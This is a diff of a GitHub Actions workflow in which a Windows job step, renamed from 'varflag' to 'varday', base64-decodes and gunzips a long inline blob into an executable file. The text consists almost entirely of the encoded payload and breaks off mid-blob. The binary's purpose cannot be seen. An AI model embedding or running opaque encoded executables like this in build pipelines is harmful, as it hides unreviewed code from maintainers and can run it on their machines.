@@ -10,228 +10,175 @@ jobs:
     runs-on: windows-2025
     timeout-minutes: 10
     steps:
-      - name: varflag
+      - name: varday
         if: always()
         shell: bash
         run: |
-          base64 -d <<'B64' | gunzip > varflag.exe
-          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
-          yeObXPXVBIAZ589e6nE1UQ3NC2YDpdCor89v8rhrG+YRCBKZ73S7nUsxR0GTebWLeYlhBJ6aEQrMKgKCJAmtanfjAgEUKjacam5t00KnZ05NfnPD/IbGJQ2h
-          YxFAoSpFwGY3NtaHDwoBQjSk5tc2zG3KV9O0im/L8W+oA4I6hHohChjZxkKDwBCtIwl5xaJ8GAMeBsG8PI0xgOEQ5wKXAAm1E6IM6RSKC7PXXKfHFaoDRJZn
-          6UIX7/XFTnetE/4iITxEGBMCRHsqhJAPGF4SAobKjOwdAxzBRx8FUUVBGCaUgzCYUDmoyYfDHMEeYOA5lNtVDb/y2SFAJyU3E1qlmnK53Y3ufCYqZhmCoaMw
-          NK8ZHjX6f418vk3xquKZJzSWNLpBSgg9gROrUNX1TvhFOlL1jXOc9a58Sj63dkGTnAL3IKRR3uRxuj3paSMAV8Pc9DSSr4T/j8mI+G5/oGTkeWsp/38n0tIR
-          2G54tpXG/uZ/FsDr4H4S7lVwryV0b5bidNwCObFlNdyj4YZ81/LP9qGokidqPXZ34xxXUxO0prk85c4mTwmyOsW3Kzxzy5wNc+tdqF0Rga9y13pcpbUYWeGs
-          dk1Fli1yuyDoHeAvIJrvcje46lXK/LkoK9S7nM0e0vj+urnrdZuNcpK6iD5NXUyeEXweef7++j98QWLxgJPH0Bn0ePoeWkVbaTvtoGfRs+l2ZjXzN+YEM1Gp
-          UhqUVmWJsk65UvmCcq1ynbJX+ZXyW1hW3a76gcqsqlTVqryqVarnVBtUX6gGVHeoJ6jvU6vUFerl6rfU76o3qKdqyjRF2pnaR7SPa6u172p7tTu1e7T7tP3a
-          q1qpbpwuR3e3bpHuDd17uh263bovdSd1/brzOpk+W6/R2/QV+kf08/Ue/ZP6FfqX9Ov1G/Sb9b36nXpOf15PGcYZ5AalwWaYYagxLDZ4Db8zrDdsNxw2nDAM
-          GNKNdxp/ZJxqLDXeb7Qb5xtXGNcaNxp3G48b+42ppntNhaZHTctNq01vmraZPjUdN/3DNGy61ZxnLjT/1PyIeZ55hfkV8ybz5+ZvzQHzOIvSYrU4LfMsr1re
-          sfRadlr2WL6ynLEMWq5ZxhbcVnBXgb3AWVBXsLDgTEGgIMU6xpppnWxdaX3J+r6107rFutd60nraOmBFC+HXweYp9Fg6i55GP0Q76Xn0eTqZGc3ImGymnlnO
-          eBmWeY65R6lTWpRFyp8oFyqfUraD7d9QvqPcoPxv5VnlZWVAOQpsX6iqVi1Star+otqmSlXnqO9WK9ST1ferZ6lnq2vUDepV6h3qA+qj6uPqb9UTNSqNQWPV
-          lGjcGq+G1TynWaP5THNc863mtOaCRq5ltDqtRVukfVb7qna99m3sp7NakS5Vl667RVepq9bV69y6J3TP6l7Vrde9rXtXd06XpJfox+qz9Fb9Ev1yvVe/Vv+6
-          /n39dv0u/V79AX2uYYpBZTAYrAaPoc3wK8MLhl2GI4ZvDKcMmcbbjeONPzRONz5sfMzoMr5o/KPxPeMmY7Ip1zTRNMmUb1pkesbkM/27qc90CDzzremaKcOc
-          Y77brDLbzKXmh80u83zzBnOfea/5gPk78wXzZbPUkmW5wzLL0mhZYllu+bXlFcs6ywbLB5YPwT/jCyYV5Bc8XrCo4MmCloLugj0FBwqOFuRaf2J9xDrHWmv9
-          vbXD+oH1Q+slK0VT1AmYGml0Nn0n/TO6nm6mn6LfpjfT2+ld9CVawmQytzHzmWVMG+NjuhiOOcdcAl8ZlIXKMmWDcrFymfI55e+Vf1K+p/xIuU95SNmvvKS8
-          prxP9RPVTPBWvcqt+rOqW7Vd9VfVUdUJ1Xequ9T5ap3aAv5aqn5GvVL9hfqk+ox6QM1oCjX3a6Zr3td8qPlY86nmC02a9k6tQjtZ+7C2TtukXar9o7ZLu03b
-          p72oHaWT6bJ15bpHsZc26fp0n+kO6k7oLuqu6kT6VP2t+nv1U/QqvUFfruc3YmUU/sdRWkJLYfZn0Tl0Li2nFfQkOo+maTWtp820jS6my+hyyAkz6dfpP9Bv
-          0R/QvfQOOpeRMwqG/59TvDYBHjn09+n0X+36XwF7TnUAPgAA
+          base64 -d <<'B64' | gunzip > varday.exe
+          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
